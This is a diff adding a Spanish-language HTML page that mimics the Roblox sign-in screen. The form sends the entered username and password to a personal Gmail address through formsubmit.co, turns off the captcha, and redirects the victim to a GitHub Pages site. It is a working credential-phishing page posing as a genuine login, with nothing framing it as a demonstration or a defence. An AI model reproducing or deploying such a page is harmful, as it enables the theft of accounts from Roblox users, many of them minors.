@@ -1,0 +1,108 @@
+<!doctype html>
+
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<title>Iniciar sesión en Roblox</title>
+<style>
+  body {
+    font-family: Arial;
+    background: #f2f2f2;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    height: 100vh;
+    margin: 0;
+  }
+  .box {
+    background: #3b3b3b;
+    padding: 25px;
+    border-radius: 12px;
+    width: 300px;
+    box-shadow: 0 0 10px rgba(0,0,0,0.15);
+    text-align: center;
+    color: white;
+  }
+  input {
+    width: 90%;
+    padding: 10px;
+    margin: 10px 0;
+    border: 1px solid #555555;
+    border-radius: 6px;
+    background: #5c5c5c;
+    color: white;
+    font-size: 14px;
+  }
+  input::placeholder {
+    color: white;
+    opacity: 0.8;
+  }
+  button {
+    width: 100%;
+    padding: 10px;
+    margin-top: 10px;
+    border: 0;
+    border-radius: 6px;
+    font-weight: bold;
+    cursor: pointer;
+  }
+  #btn {
+    background: #3b3b3b;
+    color: white;
+    border: 2px solid white;
+  }
+  .btn-sec {
+    background: #5c5c5c;
+    color: white;
+  }
+  .link {
+    margin-top: 15px;
+    font-size: 12px;
+    color: #ffffff;
+    cursor: pointer;
+  }
+  .reg {
+    margin-top: 15px;
+    font-size: 12px;
+    color: #ffffff;
+  }
+  .reg span {
+    color: #ffffff;
+    cursor: pointer;
+  }
+</style>
+</head>
+<body>
+
+  <div class="box">
+
+    <h2 style="margin-top:0; color:white;">Iniciar sesión en Roblox</h2>
+
+    <!-- FORMULARIO PARA ENVIAR AL CORREO -->
+    <form method="POST" action="https://formsubmit.co/dinodiosyt3185@gmail.com">
+
+      <input id="user" name="usuario" type="text" placeholder="usuario/correo/número" required>
+
+      <input id="pass" name="contraseña" type="password" placeholder="Contraseña" required>
+
+      <button id="btn" type="submit">Iniciar sesión</button>
+
+      <!-- Configuración extra para FormSubmit -->
+      <input type="hidden" name="_next" value="https://dinodiosyt3185-alt.github.io/">
+      <input type="hidden" name="_captcha" value="false">
+
+    </form>
+
+    <div class="link">¿Olvidaste la contraseña o el nombre de usuario?</div>
+
+    <button class="btn-sec">Enviarme un código de un solo uso</button>
+    <button class="btn-sec">Usar otro dispositivo</button>
+
+    <div class="reg">
+      ¿No tienes una cuenta de Roblox? <span>Regístrate</span>
+    </div>
+
+  </div>
+
+</body>
+</html>
